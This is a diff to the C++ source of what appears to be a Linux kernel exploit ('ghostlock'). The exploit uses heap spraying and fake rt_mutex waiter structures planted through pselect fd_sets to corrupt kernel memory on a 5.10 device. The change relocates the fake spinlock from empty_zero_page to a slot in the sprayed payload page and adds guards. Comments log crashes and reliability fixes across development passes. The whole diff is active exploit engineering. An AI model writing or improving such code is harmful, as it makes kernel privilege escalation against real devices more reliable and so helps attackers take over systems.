@@ -160,15 +160,24 @@ namespace ghostlock::route {
     uintptr_t g_slide_pi_target = 0;
 
     namespace {
-        /* GL_SEL_LOCKZERO slot budget: each armed walk dirties one 0x40 slot
-         * of empty_zero_page (spinlock+tree+owner). Past ~48 slots the zero
-         * page is too polluted for reliable userspace exec, and wrapping the
-         * 64-slot rotation reuses dirty slots whose wait_lock reads locked -
-         * the walk then retry-spins and wedges the boot (measured: W2-fail
-         * runs burned ~128 slot-uses over 64 slots). Exhausting the budget
-         * fails the route cleanly; the stage retry relaunches instead. */
+        /* pass6, crash #11: each armed walk dirties one 0x40 slot of the
+         * fake-lock area on the sprayed payload page (spinlock+tree+owner).
+         * Reusing a dirty slot makes the next walk retry-spin on a locked
+         * spinlock and wedge the boot (measured: W2-fail runs burned ~128
+         * slot-uses over 64 slots), so the rotation must never wrap within a
+         * run. Exhausting the budget fails the route cleanly; the stage retry
+         * relaunches instead. */
         std::atomic<int> g_lockzero_slots{0};
         constexpr int kLockzeroBudget = 44;
+
+        /* Fresh lock slot per armed walk (see attack::spray_lock_slot). The
+         * rotation counter is process-wide; the budget gate above keeps it
+         * under kSprayLockSlotRotation. */
+        uintptr_t next_lock_slot(uintptr_t page_base) noexcept {
+            static uint32_t slot = 0;
+            g_lockzero_slots.fetch_add(1, std::memory_order_relaxed);
+            return attack::spray_lock_slot(page_base, slot++);
+        }
     }
 
     /* pass3, crash #9 (marble / 5.10.236): the page-reclaim handshake can leave
@@ -176,12 +185,15 @@ namespace ghostlock::route {
      * zeroed rt_mutex (VM-measured: stamps absent; base holds the template). The
      * walk's rt_mutex_top_waiter then reads a nonzero rb_leftmost (observed
      * 0xc00) and the BUG_ON(w->lock != lock) deref panics in
-     * rt_mutex_adjust_prio_chain. Default the fake-lock target to
-     * empty_zero_page (all-zero by definition): trylock ok, waiters tree reads
-     * empty, owner NULL, and the walk proceeds to the erase without touching the
-     * residue. GL_SEL_LOCKZERO=0 (or off/no) restores the legacy spray-page
-     * target for debugging; otherwise the zero page is used whenever the profile
-     * provides it. */
+     * rt_mutex_adjust_prio_chain. That originally defaulted the fake-lock target
+     * to empty_zero_page (all-zero by definition). pass6, crash #11: the zero
+     * page is the userspace zero-fill source page - waiter-node bytes landing
+     * there poison every freshly faulted .bss/.data page system-wide - so the
+     * lock backing is now a fresh slot of the sprayed page's lock area
+     * (attack::spray_lock_slot: +0x2000, clear of the mm-template residue zone
+     * at the base and of every payload stamp). GL_SEL_LOCKZERO=0 (or off/no)
+     * restores the legacy fixed spray-page target (fake_lock) for debugging;
+     * otherwise the slot area is used whenever the profile opts in. */
     bool lockzero_target_enabled() noexcept {
         if (const char *ov = getenv("GL_SEL_LOCKZERO")) {
             return ov[0] != '0' && ov[0] != 'f' && ov[0] != 'F' &&
@@ -365,6 +377,43 @@ namespace ghostlock::route {
         int32_t words_per_set = pselect_words_per_set();
         int32_t compact = context->layout.compact_waiter.value_or(0);
 
+        /* pass6, crash #11 (marble / 5.10.236): the lock backing is a fresh
+         * slot of the sprayed payload page's lock area (attack::spray_lock_slot,
+         * +0x2000: clear of the mm-template residue zone at the page base,
+         * crash #9, and of every payload stamp of both layouts). The former
+         * empty_zero_page slots poisoned the userspace zero-fill source page:
+         * after the race, every freshly faulted .bss/.data page received
+         * waiter-node bytes instead of zeros and loader init died system-wide.
+         * fail closed on the pass4 pattern: if the candidate slot falls outside
+         * the sprayed span, fall back to the legacy fixed spray stamp and report
+         * (mode=guard, not fatal) instead of planting a lock the walk cannot
+         * map. W1 flip semantics are untouched: the byte0 store target words
+         * (tree_left/pi_left = request->target) keep their values. */
+        const auto img_span = profile::detected_image_span();
+        bool lockslot_ok = lockzero_target_enabled();
+        uintptr_t lockslot = 0;
+        if (lockslot_ok) {
+            const uintptr_t sbase = session::g_exploit_session.heap.current.base;
+            lockslot = next_lock_slot(sbase);
+            if (lockslot < sbase ||
+                lockslot > sbase + kernel::SKB_SEND_SIZE -
+                                   attack::kSprayLockSlotSpan) {
+                /* Same warning shape as the pass4 span guard (keys preserved;
+                 * zero=/span= now describe the slot candidate and the sprayed
+                 * page span). */
+                pr_warning("pselect lock_target mode=guard zero=%016zx "
+                           "span=[%016zx,%016zx) outside sprayed page; "
+                           "using fake_lock\n",
+                           (size_t) lockslot, (size_t) sbase,
+                           (size_t) (sbase + kernel::SKB_SEND_SIZE));
+                lockslot_ok = false;
+            }
+        }
+        const uintptr_t lock_word =
+                lockslot_ok
+                    ? lockslot
+                    : session::g_exploit_session.heap.current.fake_lock;
+
         struct pselect_waiter_word {
             int32_t word;
             uint64_t value;
@@ -391,30 +440,12 @@ namespace ghostlock::route {
             const uintptr_t task_field = split_waiter
                                              ? session::g_exploit_session.heap.current.fake_task
                                              : ghostlock::profile::slide_init_task();
-            /* pass4, crash #10 (marble / 5.10.236): the lockzero target must
-             * not be the raw image VA from empty_zero_page() — that is
-             * KIMAGE_TEXT_BASE + offset = 0xffffffc08298e000, unmapped
-             * (pgd=0), because profile offsets anchor at _text
-             * 0xffffffc008000000. Resolve through data_alias(), the same
-             * runtime base/slide path as the W1 target, and fail closed when
-             * the candidate lands outside the detected image span: fall back
-             * to the legacy spray page (mode=guard) rather than plant a lock
-             * the PI walk cannot map. A wrong-but-mapped fallback beats a
-             * right-but-unmapped panic. */
-            const auto img_span = profile::detected_image_span();
-            bool lockzero_ok = lockzero_target_enabled();
-            uintptr_t zbase = 0;
-            if (lockzero_ok) {
-                zbase = profile::empty_zero_page_alias();
-                if (!img_span.contains(zbase) || zbase > img_span.hi - 0x1000) {
-                    pr_warning("pselect lock_target mode=guard zero=%016zx "
-                               "span=[%016zx,%016zx) outside detected image; "
-                               "using spray page\n",
-                               (size_t) zbase, (size_t) img_span.lo,
-                               (size_t) img_span.hi);
-                    lockzero_ok = false;
-                }
-            }
+            /* pass4, crash #10: the lockzero target used to resolve through
+             * data_alias() into the detected image span (unmapped raw image VA
+             * => mode=guard fallback). pass6 replaces the zero-page backing
+             * entirely; the alias resolution survives only in the write
+             * guard's zero-page hard-reject class (ExploitSession::
+             * classify_write). */
             struct pselect_waiter_word words[] = {
                 /* UPSTREAM layout, execution-verified against the exact
                  * v5.10.136 lib/rbtree.c in /tmp/rbtest: pc=VALUE, right=0,
@@ -432,37 +463,26 @@ namespace ghostlock::route {
                 /* 5.10 struct rt_mutex_waiter (source-verified): task@+0x30,
                  * lock@+0x38, prio@+0x40 (matches the deposit's 0x8c there).
                  * The chain walk's line 584 takes raw_spin_trylock(
-                 * &waiter->lock): +0x38 MUST hold the zeroed fake-lock page,
+                 * &waiter->lock): +0x38 MUST hold the zeroed fake-lock area,
                  * or the walk retry-spins on a garbage spinlock (VM-measured
                  * with init_task in the slot) and exits without erasing. The
                  * +0x30 task slot is not read on this path. */
                 {8, task_field, "task"},
-                /* GL_SEL_LOCKZERO: point waiter->lock at empty_zero_page's
-                 * image alias instead of the spray page. The page-reclaim
-                 * handshake can misalign (VM-measured: stamps absent from
-                 * the leaked page; its base holds the mm template, so
-                 * trylock spins on a nonzero "spinlock"). empty_zero_page
-                 * is all-zero by definition: trylock succeeds, the waiters
-                 * tree reads empty, owner reads NULL - the walk proceeds
-                 * to the erase; its in-lock enqueue writes land in the
-                 * zero page (harmless numbers). */
-                /* GL_SEL_LOCKZERO: waiter->lock points into empty_zero_page,
-                 * advancing 0x40 bytes per route invocation. Each walk leaves
-                 * the lock acquired and its dead stack node enqueued in the
-                 * tree (spinlock=VALUE at +0, tree at +8), so reusing the
-                 * slot makes the next walk spin on a locked spinlock and
-                 * traverse a dead node (VM: spin; device: watchdog reboot
-                 * during W2). Fresh slot per route: 0x1000/0x40 = 64 slots,
-                 * enough for W1+W2+W3 attempts of one run. */
-                {9, (lockzero_ok
-                         ? [&]() -> uintptr_t {
-                               static uint32_t slot = 0;
-                               g_lockzero_slots.fetch_add(1, std::memory_order_relaxed);
-                               const uintptr_t off =
-                                       static_cast<uintptr_t>(0x40) * (slot++ & 0x3f);
-                               return zbase + off;
-                           }()
-                         : (session::g_exploit_session.heap.current.fake_lock)), "lock"},
+                /* pass6, crash #11: waiter->lock points at a fresh 0x40 slot
+                 * of the sprayed page's lock area (+0x2000, see
+                 * attack::spray_lock_slot), advancing per route invocation.
+                 * Each walk leaves the lock acquired and its dead stack node
+                 * enqueued in the tree (spinlock=VALUE at +0, tree at +8), so
+                 * reusing the slot makes the next walk spin on a locked
+                 * spinlock and traverse a dead node (VM: spin; device: watchdog
+                 * reboot during W2). The area is zeroed spray (memset in
+                 * prepare_skb_payload): trylock succeeds, the waiters tree reads
+                 * empty, owner reads NULL - the walk proceeds to the erase and
+                 * its in-lock enqueue writes land in our own page, NOT in
+                 * empty_zero_page (the crash #11 zero-fill poisoning). Fresh
+                 * slot per route: budget fail-closed below the 64-slot
+                 * rotation. */
+                {9, lock_word, "lock"},
                 {10, prio_word, "wake_prio"},
                 {11, 0, "deadline"},
                 {12, 0, "ww_ctx"},
@@ -484,18 +504,20 @@ namespace ghostlock::route {
             }
             /* pass3, crash #9 instrumentation: dump the exact lock target and
              * write words placed in the fd_set so a device run confirms the
-             * fix from logs alone. lock_mode=zero means the fake lock is
-             * empty_zero_page (all-zero; the walk reads rb_leftmost=0 -> NULL,
-             * no BUG_ON deref); lock_mode=spray is the legacy reclaimed page
-             * (the crash vector when its base holds mm-template residue).
-             * pass4, crash #10: lock_mode=guard means lockzero was requested
-             * but the resolved VA failed the detected-image-span check (the
-             * safety net, reported not fatal) and the spray page was planted;
-             * img_base/img_end are the detected image span the check used. */
+             * fix from logs alone. pass6, crash #11: mode=slot is the new
+             * default (fresh slot of the sprayed page's lock area, all-zero
+             * spray; the walk reads rb_leftmost=0 -> NULL, no BUG_ON deref, and
+             * its enqueue writes stay in our own page); mode=spray is the
+             * legacy reclaimed-page stamp (GL_SEL_LOCKZERO=0; the crash vector
+             * when its base holds mm-template residue). mode=guard means the
+             * slot machinery was requested but the candidate failed its
+             * sprayed-span check (the safety net, reported not fatal) and the
+             * legacy stamp was planted; img_base/img_end are the detected
+             * image span (key kept from pass4). */
             pr_info("pselect lock_target mode=%s lock=%016zx fake_lock=%016zx "
                     "tree_pc=%016zx tree_left=%016zx task=%016zx "
                     "lockzero_used=%d img_base=%016zx img_end=%016zx\n",
-                    lockzero_ok ? "zero"
+                    lockslot_ok ? "slot"
                                 : (lockzero_target_enabled() ? "guard" : "spray"),
                     (size_t) words[7].value,
                     (size_t) session::g_exploit_session.heap.current.fake_lock,
@@ -517,7 +539,8 @@ namespace ghostlock::route {
                 {10, 1, "pi_prio"},
                 {11, 0, "pi_deadline"},
                 {12, (session::g_exploit_session.heap.current.fake_task), "task"},
-                {13, (session::g_exploit_session.heap.current.fake_lock), "lock"},
+                /* pass6: same evicted lock backing as the compact branch. */
+                {13, lock_word, "lock"},
                 {14, 3, "wake_state"},
             };
             /* pass5: the 6.6 layout's only address-bearing words. */
